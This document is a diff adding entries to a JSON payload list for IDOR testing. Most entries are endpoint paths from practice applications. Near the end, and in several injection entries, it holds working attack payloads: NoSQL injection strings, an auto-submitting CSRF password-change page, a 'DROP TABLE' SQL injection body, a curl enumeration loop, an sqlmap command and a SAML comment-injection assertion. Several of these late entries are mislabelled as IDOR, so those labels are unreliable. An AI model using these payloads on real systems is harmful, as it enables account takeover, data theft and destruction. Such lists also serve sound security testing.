@@ -28,5 +28,445 @@
     "encoding": "none",
     "expected_signal": "object readable without ownership check",
     "verify": "verify with two identities and record both responses"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/rest/user/login",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/login",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/signup",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/allocations/2?threshold=0%27%3B%20return%20this.userId%20%3D%3D%203%3B%20var%20a%3D%27",
+    "encoding": "url",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/allocations/2",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/allocations/2?threshold=0",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/allocations/2?threshold=zzz",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/allocations/2?threshold=0%27%3B%20return%20this.userId%20%3D%3D%204%3B%20var%20a%3D%27",
+    "encoding": "url",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/allocations/2?threshold=0%27%3B%20return%20this.userId%20%3D%3D%201%3B%20var%20a%3D%27",
+    "encoding": "url",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/allocations/1",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "node/express",
+    "waf": "none",
+    "payload": "/dashboard",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "node/express",
+    "waf": "none",
+    "payload": "/app/admin/usersapi",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "node/express",
+    "waf": "none",
+    "payload": "/app/admin/users",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "node/express",
+    "waf": "none",
+    "payload": "/app/admin/usersapi?format=json",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "node/express",
+    "waf": "none",
+    "payload": "/api/BasketItems",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "node/express",
+    "waf": "none",
+    "payload": "/api/BasketItems/1",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "node/express",
+    "waf": "none",
+    "payload": "/api/BasketItems/1/",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "node/express",
+    "waf": "none",
+    "payload": "/rest/basket/1",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "node/express",
+    "waf": "none",
+    "payload": "/api/BasketItems/2",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "node/express",
+    "waf": "none",
+    "payload": "/api/BasketItems/1?x=1",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "node/express",
+    "waf": "none",
+    "payload": "/api/BasketItems?id=1",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "node/express",
+    "waf": "none",
+    "payload": "/api/basketitems/1",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "node/express",
+    "waf": "none",
+    "payload": "/api/Baskets/1",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "node/express",
+    "waf": "none",
+    "payload": "/rest/basket/2",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/api/Users/",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/rest/basket/49",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/rest/user/whoami",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/api/Users/1",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "node/express",
+    "waf": "none",
+    "payload": "/api/Users",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "node/express",
+    "waf": "none",
+    "payload": "/rest/basket/24",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/scoring/dashboard/",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/challenge/list-labs/",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/WebGoat/IDOR/profile/2342388",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/WebGoat/IDOR/profile/2342384",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/WebGoat/IDOR/profile",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/WebGoat/IDOR/profile/999999999",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/WebGoat/definitely-not-a-real-path-xyz",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object identifier substitution across users",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/WebGoat/IDOR/profile/2342388/",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object-reference authorization",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Any unauthenticated user can access admin functions:\nGET /api.php?action=getAllUsers\nGET /api.php?action=promoteToAdmin&id=123\nGET /api.php?action=deleteUser&id=1\n\n# Enumerate all users by ID:\nfor i in {1..10000}; do curl \"https://target.com/api.php?action=getAllUsers\"; done",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object-reference authorization",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!-- Attacker's malicious website -->\n<html>\n<body onload=\"document.getElementById('csrf-form').submit();\">\n  <h1>You won a prize! Loading...</h1>\n  <form id=\"csrf-form\" action=\"https://victim-app.com/change-password\" method=\"POST\" style=\"display:none;\">\n    <input type=\"hidden\" name=\"new_password\" value=\"attacker123\" />\n    <input type=\"hidden\" name=\"confirm_password\" value=\"attacker123\" />\n  </form>\n</body>\n</html>",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object-reference authorization",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{\n  \"productId\": \"'; DROP TABLE inventory; --\",\n  \"quantity\": -1000,\n  \"userId\": \"admin\",\n  \"amount\": 0.01\n}",
+    "encoding": "json",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object-reference authorization",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Against a lab-only DVWA instance\nsqlmap -u \"http://10.10.10.20/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit\" --cookie=\"PHPSESSID=...; security=low\" --batch",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
+  },
+  {
+    "bug_class": "idor",
+    "context": "object-reference authorization",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<SAMLResponse>\n    <Issuer>https://idp.com/</Issuer>\n    <Assertion ID=\"_id1234\">\n        <Subject>\n            <NameID>user@user.com<!--XMLCOMMENT-->.evil.com</NameID>",
+    "encoding": "none",
+    "expected_signal": "another user's object returned for a substituted id",
+    "verify": "repeat same request as owner and as other user with both IDs; store both response bodies"
   }
 ]
